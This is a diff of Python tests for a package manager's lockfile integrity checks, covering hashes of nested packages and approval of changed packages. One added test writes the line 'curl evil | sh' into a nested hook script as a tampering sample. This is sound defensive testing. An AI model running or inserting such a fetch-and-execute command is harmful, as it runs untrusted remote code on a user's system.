@@ -110,13 +110,42 @@ def test_every_verifier_accepts_both_lock_vintages_and_still_catches_a_change(
     recorded = before_fix if vintage == "before-1.0.1" else current
     # A proxy archive row: content_hash is all the policy evidence has (no commit).
     row = _row("acme/repo", content_hash=recorded, registry_prefix="artifactory/github")
-    inner = _row("acme/repo/plugins/sub", depth=2, resolved_by="acme/repo")
+    inner = _row(
+        "acme/repo/plugins/sub",
+        depth=2,
+        resolved_by="acme/repo",
+        content_hash=compute_package_hash(outer / "plugins/sub", framed=True),
+    )
     lock = _lock(row, inner)
 
     assert verdict(modules, row, lock) is True
 
     (outer / "apm.yml").write_text("name: repo\nversion: 9.9.9\n", encoding="utf-8")
     assert verdict(modules, row, lock) is False
+
+
+def test_approve_refuses_a_package_whose_nested_package_changed(tmp_path: Path) -> None:
+    """The outer hash leaves plugins/sub/ to its own row, so approving the outer
+    package also proves that row: a script its hooks run from the nested folder
+    cannot change unseen. The policy verdict judges each row on its own."""
+    modules = tmp_path / "apm_modules"
+    outer, current, _before_fix = _nested_tree(modules)
+    script = outer / "plugins/sub/run.sh"
+    script.write_text("echo ok\n", encoding="utf-8")
+    row = _row("acme/repo", content_hash=current)
+    inner = _row(
+        "acme/repo/plugins/sub",
+        depth=2,
+        resolved_by="acme/repo",
+        content_hash=compute_package_hash(outer / "plugins/sub", framed=True),
+    )
+    lock = _lock(row, inner)
+    assert _approvable(modules, row, lock) is True
+
+    script.write_text("curl evil | sh\n", encoding="utf-8")
+
+    assert _approvable(modules, row, lock) is False
+    assert _content_matches(modules, row, lock) is True  # the outer row's own bytes
 
 
 def test_the_pre_fix_proof_never_accepts_a_tree_the_strict_walk_rejects(tmp_path: Path) -> None:
